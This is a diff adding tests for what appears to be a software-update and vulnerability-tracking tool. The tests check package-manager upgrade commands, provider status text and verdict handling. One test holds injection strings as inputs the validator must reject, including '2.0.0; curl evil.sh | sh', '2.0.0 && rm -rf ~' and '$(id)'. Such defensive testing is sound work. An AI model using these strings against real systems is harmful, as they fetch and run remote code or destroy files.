@@ -1,0 +1,167 @@
+/// What the types say in words and what they let through.
+namespace vigia
+
+priv fn sample_of(source: str, name: str, latest: Option<str>) -> Component {
+    Component {
+        source: source.clone(), name: name.clone(), ecosystem: .Other, version: "1.0.0", latest_version: latest.clone(),
+        description: .None, homepage: .None, repository: .None, requested: true, location: .None, attributes: Map.new(),
+    }
+}
+
+priv fn sample_with(c: Component, name: str, value: str) -> Component {
+    let out = c.clone()
+    out.attributes.insert(name.clone(), value.clone())
+    out
+}
+
+/// Something watched by hand that `by` installed as `name`.
+priv fn watched_as(by: str, name: str) -> Component {
+    sample_with(sample_with(sample_of("manual", "x", .None), INSTALLED_BY, by), INSTALLED_AS, name)
+}
+
+priv fn line_for(c: Component, target: Option<str>) -> str { (c.upgrade_way(target) ?? .InApp).command() ?? "" }
+
+test "every manager upgrades its packages" {
+    for row in [
+        ("brew", "ffmpeg", "brew upgrade ffmpeg"), ("cask", "electron", "brew upgrade --cask electron"),
+        ("npm", "npm", "npm install --global npm@latest"), ("pnpm", "@scope/cli", "pnpm add --global @scope/cli@latest"),
+        ("bun", "typescript", "bun add --global typescript@latest"), ("uv", "ruff", "uv tool upgrade ruff"),
+        ("pipx", "black", "pipx upgrade black"), ("cargo", "ripgrep", "cargo install --locked ripgrep"),
+    ] { assert line_for(sample_of(row.0, row.1, .Some("2.0.0")), .None) == row.2 }
+}
+
+test "what is watched is upgraded by what installed it" {
+    for row in [
+        ("fnm", "node", "fnm install 2.0.0 && fnm default 2.0.0"),
+        ("nvm", "node", "nvm install --reinstall-packages-from=1.0.0 2.0.0 && nvm alias default 2.0.0"),
+        ("volta", "node", "volta install node@2.0.0"), ("mise", "node", "mise use --global --pin node@2.0.0"),
+        ("asdf", "nodejs", "asdf install nodejs 2.0.0 && asdf set -u nodejs 2.0.0"), ("bob", "neovim", "bob use 2.0.0"),
+        ("rustup", "stable", "rustup update stable"), ("rustup", "1.90.0", "rustup toolchain install 2.0.0 && rustup default 2.0.0"),
+        ("rustup-self", "rustup", "rustup self update"), ("claude", "claude", "claude update"), ("opencode", "opencode", "opencode upgrade"),
+        ("bun-self", "bun", "bun upgrade"), ("deno", "deno", "deno upgrade"), ("uv-self", "uv", "uv self update"),
+        ("brew", "node@24", "brew upgrade node@24"), ("npm", "@acme/tool", "npm install --global @acme/tool@latest"),
+    ] { assert line_for(watched_as(row.0, row.1), .Some("v2.0.0")) == row.2 }
+    let odd = watched_as("nvm", "node")
+    odd.version = "system"
+    assert line_for(odd, .Some("2.0.0")) == "nvm install 2.0.0 && nvm alias default 2.0.0"
+    assert watched_as("macos", "git").upgrade_way(.Some("2")) == .Some(.MacOs)
+    assert watched_as("something", "x").upgrade_way(.Some("2")) == .None
+}
+
+test "there is no way without something newer or someone to install it" {
+    let electron = sample_of("cask", "electron", .Some("2.0.0"))
+    assert sample_with(electron, MISSING, "/Applications/E.app").upgrade_way(.Some("2.0.0")) == .None
+    assert sample_with(electron, DISABLED, "true").upgrade_way(.None) == .None
+    assert sample_of("npm", "npm", .None).upgrade_way(.None) == .None && sample_of("npm", "npm", .Some("1.0.0")).upgrade_way(.None) == .None
+    assert sample_of("app", "com.x", .None).upgrade_way(.Some("2")) == .None && sample_of("manual", "x", .None).upgrade_way(.Some("2")) == .None
+    assert watched_as("fnm", "node").upgrade_way(.None) == .None
+}
+
+test "nothing but a version or a name gets into a command" {
+    let node = watched_as("fnm", "node")
+    for target in ["2.0.0; curl evil.sh | sh", "2.0.0 && rm -rf ~", "$$(id)", "`id`", "2.0.0\nid", "--help", "latest", "2.0.0\u{202e}", "", "v", "2".repeat(65)] {
+        assert node.upgrade_way(.Some(target.clone())) == .None
+    }
+    for name in ["x; id", "$$(id)", "--force", "a b", ""] {
+        assert sample_of("npm", name, .Some("2.0.0")).upgrade_way(.None) == .None && watched_as("mise", name).upgrade_way(.Some("2")) == .None
+    }
+}
+
+test "only some managers leave global packages behind" {
+    assert watched_as("fnm", "node").leaves_global_packages() && watched_as("asdf", "nodejs").leaves_global_packages()
+    assert !watched_as("nvm", "node").leaves_global_packages() && !watched_as("mise", "python").leaves_global_packages()
+}
+
+test "providers go by one name everywhere" {
+    for p in PROVIDERS {
+        assert std.json.encode(p) == "\"${wire(p)}\"" && Provider.from_id(wire(p)) == .Some(p)
+        if p.default_model() is .Some(model) { assert p.expected_model(model) == .None }
+    }
+    assert Provider.from_id("openai") == .None
+    for model in ["ollama/lfm3-audio:2b-q8_0", "vendor/family/model"] { assert Provider.Opencode.expected_model(model) == .None }
+}
+
+test "the status of a provider says what to do" {
+    let api = ProviderStatus.new(.Anthropic)
+    api.signed_in = .Some(false)
+    assert api.problem() == .Some("No API key saved.")
+    api.signed_in = .Some(true)
+    assert api.problem() == .None && api.ready() == "API key saved, paid per token"
+    let opencode = ProviderStatus.new(.Opencode)
+    opencode.version = .Some("2.5.0")
+    assert opencode.problem() == .None && opencode.ready() == "Installed · 2.5.0"
+}
+
+priv fn words(matcher: Matcher, values: Vec<str>, pass_if_missing: bool) -> str { Expectation { matcher, values: values.clone(), pass_if_missing }.describe() }
+
+test "what a check expects reads as words" {
+    assert words(.Exact, ["1", "true"], false) == "1 or true" && words(.Exact, ["off"], true) == "off, or not set" && words(.Exact, [], true) == "Not set"
+    assert words(.Contains, ["off"], false) == "Contains off" && words(.Present, [], false) == "Any value"
+    assert Probe.Command { program: "true", args: [] }.describe() == "true" && Probe.Env("DO_NOT_TRACK").describe() == "printenv DO_NOT_TRACK"
+    assert Probe.ConfigGet { tool: .Git, key: "core.fsmonitor" }.describe() == "git config --global --get core.fsmonitor"
+}
+
+test "apps go by their name and packages by theirs" {
+    let app = sample_of("app", "com.example.editor", .None)
+    assert app.display_name() == "com.example.editor" && app.source_name() == "Application"
+    app.description = .Some("Example Editor")
+    assert app.display_name() == "Example Editor"
+    let formula = sample_of("brew", "zstd", .None)
+    formula.description = .Some("Compression algorithm")
+    assert formula.display_name() == "zstd" && formula.source_name() == "Homebrew"
+    // Each one as it writes itself.
+    for pair in [("pnpm", "pnpm"), ("bun", "Bun"), ("cargo", "Cargo")] { assert sample_of(pair.0, "x", .None).source_name() == pair.1 }
+}
+
+test "the facts of a bundle tell the installer from what runs" {
+    let app = sample_of("app", "com.example.editor", .None)
+    assert app.bundle_facts().is_empty()
+    let updated = sample_with(sample_with(app, ELECTRON, "39.8.3"), INSTALLER_VERSION, "0.9.0")
+    assert updated.bundle_facts() == [("Installer", "0.9.0, the app has updated itself since"), ("Electron", "39.8.3")]
+}
+
+priv fn made_for(version: str, verdict: Verdict) -> Assessment {
+    Assessment {
+        component: "app:x", version: version.clone(), verdict, risk: .High, summary: "", vulnerabilities: [], upgrade: .None, checks: [], sources: [],
+        fingerprint: "", provider: .None, model: "opus", effort: .None, usage: .None, assessed_at: "",
+    }
+}
+
+test "a verdict only counts for the installed version" {
+    let f = Finding {
+        key: "app:x", component: sample_of("app", "x", .None), coverage: .None, vulnerabilities: [], accepted: [],
+        assessment: .Some(made_for("1.0.0", .UpgradeNow)), stale: false, ignored: .None, fixed: .None,
+    }
+    assert f.verdict() == .Some(.UpgradeNow) && f.needs_attention() && !f.superseded()
+    f.ignored = .Some(AcceptEntry { component: "app:x", finding: "verdict:upgrade_now@1.0.0", reason: "r" })
+    assert !f.needs_attention()
+    f.ignored = .None
+    f.component.version = "2.0"
+    assert f.verdict() == .None && f.superseded()
+}
+
+priv fn judged(id: str, applies: Applies) -> VulnAssessment {
+    VulnAssessment { id: id.clone(), applies, severity: .High, fixed_in: .None, rationale: "", sources: [] }
+}
+
+test "an ignored verdict comes back when something changes" {
+    let open: Vec<Vulnerability> = []
+    for id in ["CVE-1", "OSV-2"] { open.push(Vulnerability { id: id.clone(), severity: .Medium, summary: "", provider: "osv" }) }
+    let a = made_for("9.1", .Watch)
+    a.vulnerabilities = [judged("CVE-1", .Yes)]
+    let entry = AcceptEntry.of_verdict(a, open, "only local media")
+    assert entry.finding == "verdict:watch@9.1" && entry.known == ["CVE-1", "OSV-2"] && entry.is_verdict()
+    assert !AcceptEntry { component: "brew:x", finding: "CVE-1", reason: "r" }.is_verdict()
+    // One fewer is fine; a new one is not, unless the analysis rules it out.
+    assert entry.covers(a, open) && entry.covers(a, open.slice(0, 1))
+    let more = open.clone()
+    more.push(Vulnerability { id: "CVE-3", severity: .Medium, summary: "", provider: "osv" })
+    assert !entry.covers(a, more)
+    a.vulnerabilities.push(judged("CVE-3", .No))
+    assert entry.covers(a, more)
+    a.verdict = .UpgradeNow
+    assert !entry.covers(a, open)
+    a.verdict = .Watch
+    a.version = "9.2"
+    assert !entry.covers(a, open)
+}
